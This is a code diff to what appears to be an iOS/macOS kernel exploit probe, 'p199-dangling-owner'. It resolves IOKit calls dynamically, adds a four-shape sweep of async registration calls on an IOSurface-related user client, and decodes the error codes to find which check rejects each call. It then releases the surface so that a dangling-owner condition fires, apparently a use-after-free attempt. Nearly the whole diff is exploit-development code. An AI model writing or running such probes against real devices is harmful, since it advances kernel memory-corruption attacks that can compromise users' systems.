@@ -52,6 +52,11 @@ typedef CFMutableDictionaryRef (*p199_match_t)(const void *);
 typedef io_obj_t (*p199_getsvc_t)(mach_port_t, CFDictionaryRef);
 typedef kern_return_t (*p199_open_t)(io_obj_t, mach_port_t, uint32_t, io_obj_t *);
 typedef kern_return_t (*p199_close_t)(io_obj_t);
+typedef kern_return_t (*p199_struct_t)(io_obj_t, uint32_t,
+                                       const void *, uint32_t,
+                                       const void *, uint32_t,
+                                       void *, uint32_t *,
+                                       void *, uint32_t *);
 typedef kern_return_t (*p199_acall_t)(io_obj_t, uint32_t, mach_port_t,
                                      uint64_t *, uint32_t,
                                      const uint64_t *, uint32_t,
@@ -62,7 +67,7 @@ typedef CFTypeRef (*p199_create_t)(CFDictionaryRef);
 typedef uint32_t (*p199_getid_t)(CFTypeRef);
 typedef void (*p199_rel_t)(CFTypeRef);
 
-#define P199_BUILD      @"p199-dangling-owner-v1"
+#define P199_BUILD      @"p199-dangling-owner-v2-shapesweep"
 #define P199_N_DANGLE   8
 #define P199_CHURN      64
 
@@ -70,6 +75,7 @@ static p199_match_t   sMatch;
 static p199_getsvc_t  sGetSvc;
 static p199_open_t    sOpen;
 static p199_close_t   sClose;
+static p199_struct_t  sStruct;
 static p199_acall_t   sACall;
 static p199_create_t  sCreate;
 static p199_getid_t   sGetID;
@@ -92,12 +98,29 @@ static mach_port_t p199_wake(void) {
         return MACH_PORT_NULL;
     return p;
 }
-/* the p168-proven shape-1 async contract (the ONLY shape that registers) */
-static kern_return_t p199_reg(io_obj_t c, uint32_t sel, const p199_in24_t *in, mach_port_t wp) {
+/* the p168-proven shape-1 async contract (the ONLY shape that registers).
+   v2 fix: the wake port needs a SEND right inserted before the async call
+   (the MIG message embeds the port; a bare receive right can't travel).
+   Also added: the 4-shape calibration sweep from p168 — the 2c2-vs-2c9-
+   vs-2e2-vs-0 decode tells us exactly which gate rejects the call. */
+static kern_return_t p199_regshape(io_obj_t c, uint32_t sel, const p199_in24_t *in,
+                                   int shape, mach_port_t wp, BOOL withSend) {
     p199_in24_t buf = in ? *in : (p199_in24_t){0,0,0};
-    uint64_t ref = 0x1122334455667788ull;
+    uint64_t ref = 0x1122334455667788ull, zero = 0;
     uint32_t soc = 0;
-    return sACall(c, sel, wp, &ref, 1, NULL, 0, &buf, sizeof(buf), NULL, &soc, NULL, 0);
+    if (withSend && wp)
+        mach_port_insert_right(mach_task_self(), wp, wp, MACH_MSG_TYPE_MAKE_SEND);
+    switch (shape) {
+        case 0:  return sStruct ? sStruct(c, sel, &buf, sizeof(buf), NULL, 0, NULL, NULL, NULL, NULL)
+                                : (kern_return_t)0xe00002c2;
+        case 1:  return sACall(c, sel, wp, &ref, 1, NULL, 0, &buf, sizeof(buf), NULL, &soc, NULL, 0);
+        case 2:  return sACall(c, sel, wp, &zero, 1, NULL, 0, &buf, sizeof(buf), NULL, &soc, NULL, 0);
+        case 3:  return sACall(c, sel, wp, &ref, 1, NULL, 0, &buf, sizeof(buf), NULL, NULL, NULL, 0);
+        default: return sACall(c, sel, wp, NULL, 0, NULL, 0, &buf, sizeof(buf), NULL, &soc, NULL, 0);
+    }
+}
+static kern_return_t p199_reg(io_obj_t c, uint32_t sel, const p199_in24_t *in, mach_port_t wp) {
+    return p199_regshape(c, sel, in, 1, wp, YES);   /* v2: with send right */
 }
 /* drain one message from the wake port (300ms) — returns bytes or 0 */
 static mach_msg_size_t p199_drain(mach_port_t wp) {
@@ -159,6 +182,7 @@ static CFTypeRef p199_mk_surf(void) {
     sGetSvc = (p199_getsvc_t)dlsym(iokit, "IOServiceGetMatchingService");
     sOpen   = (p199_open_t)dlsym(iokit, "IOServiceOpen");
     sClose  = (p199_close_t)dlsym(iokit, "IOServiceClose");
+    sStruct = (p199_struct_t)dlsym(iokit, "IOConnectCallStructMethod");
     sACall  = (p199_acall_t)dlsym(iokit, "IOConnectCallAsyncMethod");
     sCreate = (p199_create_t)dlsym(RTLD_DEFAULT, "IOSurfaceCreate");
     sGetID  = (p199_getid_t)dlsym(RTLD_DEFAULT, "IOSurfaceGetID");
@@ -212,8 +236,20 @@ static CFTypeRef p199_mk_surf(void) {
     O([NSString stringWithFormat:@"[surf] %@ sid=%u", s ? @"ok" : @"fail", sid]);
     mach_port_t wp = p199_wake();
     p199_in24_t reg = { sid, 1, sid };       /* {surface id, 1, dup key} — the p168 contract */
+    /* v2: the 4-shape calibration sweep (with send-right) — decode which
+       gate the 2c2 came from: 0=sync 2c2 (asyncRef==NULL); 1=the contract;
+       2=ref0 registers; 3=outputCnt=NULL variant; 2c9=dup; 2e2=dummy table */
+    O(@"[A] shape sweep (send-right inserted on the wake port):");
+    for (int shape = 0; shape < 4; shape++) {
+        kern_return_t r = p199_regshape(conn, 17, &reg, shape, wp, YES);
+        O([NSString stringWithFormat:@"      shape=%d -> kr=%#x", shape, (unsigned)r]);
+        if (r == KERN_SUCCESS) {
+            p199_in24_t dg = { sid, 1, sid };
+            p199_regshape(conn, 18, &dg, shape, wp, YES);   /* clean the node */
+        }
+    }
     kr = p199_reg(conn, 17, &reg, wp);
-    O([NSString stringWithFormat:@"[A] register sel-17 (async contract) -> kr=%#x (%@)",
+    O([NSString stringWithFormat:@"[A] register sel-17 (shape-1 + send right) -> kr=%#x (%@)",
        (unsigned)kr, kr == KERN_SUCCESS ? @"node registered" : @"refused"]);
     if (kr == KERN_SUCCESS && s) {
         sRel(s);                             /* the unused transition fires the fanout */
